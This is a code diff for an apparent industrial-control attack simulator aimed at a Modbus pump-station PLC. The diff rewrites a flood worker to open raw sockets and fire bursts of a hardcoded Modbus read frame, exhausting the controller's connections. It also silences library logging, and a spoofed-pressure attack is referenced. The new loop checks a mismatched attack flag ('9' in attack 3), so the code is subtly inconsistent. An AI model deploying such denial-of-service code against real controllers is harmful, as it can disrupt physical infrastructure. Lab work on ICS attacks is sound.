@@ -2,16 +2,17 @@ import os
 import time
 import json
 import logging
+import socket
 import threading
 from flask import Flask, render_template_string, request, jsonify
 from pymodbus.client import ModbusTcpClient
 
-# Configure logging for Azure Log Analytics ingestion
+# Configure logging
 logging.basicConfig(
     level=logging.INFO,
     format="%(asctime)s [%(levelname)s] %(message)s"
 )
-
+logging.getLogger("pymodbus").setLevel(logging.CRITICAL)
 # Container Environment Configurations
 PLC_HOST = os.environ.get("PLC_HOST", "pump-station-openplc")
 PLC_PORT = int(os.environ.get("PLC_PORT", 502))
@@ -139,28 +140,28 @@ def attack_2(spoof_psi=120.0, num_workers=4):
 
 def _attack_3_flood_worker(worker_id):
     """Sub-worker thread for Attack 3 to exhaust sockets and flood queries continuously."""
-    client = None
+    
+    RAW_MODBUS_READ_FRAME = b"\x00\x01\x00\x00\x00\x06\x01\x03\x00\x00\x00\x0a"
     while True:
         with state_lock:
             if not attack_flags["3"]:
                 break
         try:
-            # Open socket and execute rapid-fire queries without teardown to exhaust controller socket pool
-            client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
-            if client.connect():
-                for _ in range(30):
-                    with state_lock:
-                        if not attack_flags["3"]:
-                            break
-                    client.read_holding_registers(address=0, count=10)
-                # Hold socket connection briefly to saturate thread pool
-                time.sleep(0.05)
-                client.close()
-            else:
-                time.sleep(0.1)
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.0)
+            s.connect((PLC_HOST, PLC_PORT))
+            
+            # Fire rapid raw frames without waiting to parse responses
+            for _ in range(50):
+                with state_lock:
+                    if not attack_flags["9"]:
+                        break
+                s.sendall(RAW_MODBUS_READ_FRAME)
+                time.sleep(0.001)
+                
+            time.sleep(0.02)
+            s.close()
         except Exception:
-            if client:
-                client.close()
             time.sleep(0.1)
 
 def attack_3(num_workers=30):
